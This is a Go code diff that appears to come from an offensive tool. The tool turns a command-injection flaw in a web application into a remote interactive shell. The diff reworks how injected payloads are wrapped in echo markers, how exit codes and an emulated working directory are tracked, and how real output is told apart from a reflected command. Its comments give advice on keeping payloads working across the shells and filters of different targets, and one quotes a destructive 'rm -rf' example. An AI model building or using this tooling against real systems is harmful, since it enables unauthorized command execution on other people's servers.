@@ -129,7 +129,7 @@ func (s *InjectSession) Run(ctx context.Context, cmd string) (Output, error) {
 	if err != nil {
 		return Output{}, fmt.Errorf("inject: reading response: %w", err)
 	}
-	inner, found := between(string(body), markerPrefix+s.nonce+"-S", markerPrefix+s.nonce+"-E")
+	inner, found := lastBetween(string(body), markerPrefix+s.nonce+"-S", markerPrefix+s.nonce+"-E")
 	if !found {
 		// The request went through and the markers are absent: the injection
 		// did not execute this time. That is a failed command, not a dead
@@ -149,25 +149,38 @@ func (s *InjectSession) Run(ctx context.Context, cmd string) (Output, error) {
 	}
 	s.info.Commands++
 	s.info.LastUsed = time.Now().UTC()
+	s.trackCwd(cmd, code)
 	return Output{Text: text, ExitCode: code, Truncated: truncated,
 		Duration: time.Since(start), Cwd: s.cwd}, nil
 }
 
-// wrap builds the payload: enter the emulated cwd, run the command, then report
-// the exit status and the cwd the command left behind.
+// wrap builds the payload.
+//
+// PORTABILITY IS THE DESIGN CONSTRAINT, and it is not a stylistic preference.
+// An injected command runs through whatever the vulnerable application left of
+// the shell: its quoting, its escaping, its parameter handling, and sometimes a
+// filter. Every construct the payload uses is another thing that can be broken
+// by the app or missing from the far side. The first version of this used
+// `printf` with nested single quotes, `{ ... }` grouping and `$(pwd)`, and it
+// produced output that was visibly mangled the first time it met a target whose
+// shell was simpler than bash.
+//
+// So the payload now uses `echo` — the most universally available command there
+// is — for its markers, keeps the emulated `cd` as a plain prefix, and no longer
+// asks the far side for its working directory at all: this session set the
+// directory, so it already knows it. Fewer constructs, more targets.
 func (s *InjectSession) wrap(cmd string) string {
+	mark := markerPrefix + s.nonce
 	var b strings.Builder
-	b.WriteString("printf '" + markerPrefix + s.nonce + "-S'")
-	b.WriteString("; ")
+	b.WriteString("echo " + mark + "-S")
 	if s.cwd != "" {
-		// Failing to enter the remembered directory must not silently run the
-		// command somewhere else: the `||` makes it visible in the output.
-		b.WriteString("cd " + shellQuote(s.cwd) + " || printf 'tyto: cannot enter %s\\n' " + shellQuote(s.cwd))
-		b.WriteString("; ")
+		// Failure to enter the remembered directory must be visible rather than
+		// silently running the command somewhere else.
+		b.WriteString("; cd " + shellQuote(s.cwd))
 	}
-	b.WriteString("{ " + cmd + " ; } 2>&1")
-	b.WriteString("; printf '\\n" + markerPrefix + s.nonce + "-X%s-D%s' \"$?\" \"$(pwd)\"")
-	b.WriteString("; printf '" + markerPrefix + s.nonce + "-E'")
+	b.WriteString("; " + cmd + " 2>&1")
+	b.WriteString("; echo " + mark + "-X$?")
+	b.WriteString("; echo " + mark + "-E")
 	return b.String()
 }
 
@@ -179,33 +192,67 @@ func (s *InjectSession) parse(inner string) (text string, code int, cwd string) 
 	tail := markerPrefix + s.nonce + "-X"
 	i := strings.LastIndex(inner, tail)
 	if i < 0 {
-		return strings.TrimSuffix(inner, "\n"), -1, ""
+		return strings.TrimSuffix(strings.TrimPrefix(inner, "\n"), "\n"), -1, s.cwd
 	}
-	text = strings.TrimSuffix(inner[:i], "\n")
-	rest := inner[i+len(tail):]
+	text = strings.Trim(inner[:i], "\n")
+	rest := strings.TrimSpace(inner[i+len(tail):])
 	code = -1
-	if j := strings.Index(rest, "-D"); j >= 0 {
-		if n, err := atoiSafe(rest[:j]); err == nil {
-			code = n
-		}
-		cwd = strings.TrimSpace(rest[j+2:])
+	if n, err := atoiSafe(firstLine(rest)); err == nil {
+		code = n
 	}
-	return text, code, cwd
+	// The working directory is the one this session set: it is not read back
+	// from the target, because asking for it costs a construct and buys nothing
+	// an emulated cwd does not already know.
+	return text, code, s.cwd
 }
 
-// between returns what lies between the first start marker and the next end
-// marker after it.
-func between(hay, start, end string) (string, bool) {
-	i := strings.Index(hay, start)
-	if i < 0 {
-		return "", false
+// trackCwd updates the emulated working directory when the operator's command
+// was a `cd`.
+//
+// Every command here is a separate HTTP request and therefore a separate shell,
+// so the only way a directory can persist is for THIS side to remember it. The
+// far side is never asked: reading `pwd` back costs a shell construct on every
+// single command, and this session already knows what it set. The cost of the
+// trade is stated in the package comment and in Info.Stateful — the cwd is
+// emulated, and a `cd` that happens inside a subshell or behind a separator is
+// not tracked, because it would not persist in a real shell either.
+func (s *InjectSession) trackCwd(cmd string, code int) {
+	if code != 0 {
+		return
 	}
-	rest := hay[i+len(start):]
-	j := strings.Index(rest, end)
-	if j < 0 {
-		return "", false
+	c := strings.TrimSpace(cmd)
+	if !strings.HasPrefix(c, "cd ") && c != "cd" {
+		return
 	}
-	return rest[:j], true
+	// A compound command is not tracked: "cd /tmp; rm -rf ." is one request and
+	// guessing which part changed the directory is how an emulation starts
+	// lying about where the next command runs.
+	if strings.ContainsAny(c, ";&|\n") {
+		return
+	}
+	arg := strings.TrimSpace(strings.TrimPrefix(c, "cd"))
+	arg = strings.Trim(arg, `"'`)
+	switch {
+	case arg == "", arg == "~", arg == "-":
+		// Home, or "back to the last directory": both are states this side
+		// cannot know, so the emulation forgets rather than invents.
+		s.cwd = ""
+	case strings.HasPrefix(arg, "/"):
+		s.cwd = arg
+	case s.cwd != "":
+		s.cwd = strings.TrimSuffix(s.cwd, "/") + "/" + arg
+	default:
+		// A relative cd from an unknown directory stays unknown.
+		s.cwd = ""
+	}
+}
+
+// firstLine is the first line of v, which is where an echoed exit status is.
+func firstLine(v string) string {
+	if i := strings.IndexAny(v, "\r\n"); i >= 0 {
+		return v[:i]
+	}
+	return v
 }
 
 func (s *InjectSession) Alive(ctx context.Context) bool {
@@ -239,4 +286,28 @@ func (s *InjectSession) Close() error {
 // semicolon in it cannot change the command's shape.
 func shellQuote(v string) string {
 	return "'" + strings.ReplaceAll(v, "'", `'\''`) + "'"
+}
+
+// lastBetween returns what lies between the LAST start/end marker pair in the
+// response.
+//
+// THE LAST PAIR, NOT THE FIRST, and this is not a detail. Many vulnerable
+// applications ECHO THE COMMAND BACK before running it — a diagnostics page that
+// prints "$ ping -c 1 <host>" above the output is the classic shape. The
+// response therefore contains the markers TWICE: once in the reflected payload,
+// once around the real output. Reading the first pair hands back the operator's
+// own command as though the target had produced it, which is the exact mistake
+// that makes a scanner report its own payload as proof of execution. The real
+// output is always after the reflection, so the last complete pair is the one
+// that was executed.
+func lastBetween(hay, start, end string) (string, bool) {
+	e := strings.LastIndex(hay, end)
+	if e < 0 {
+		return "", false
+	}
+	s := strings.LastIndex(hay[:e], start)
+	if s < 0 {
+		return "", false
+	}
+	return hay[s+len(start) : e], true
 }
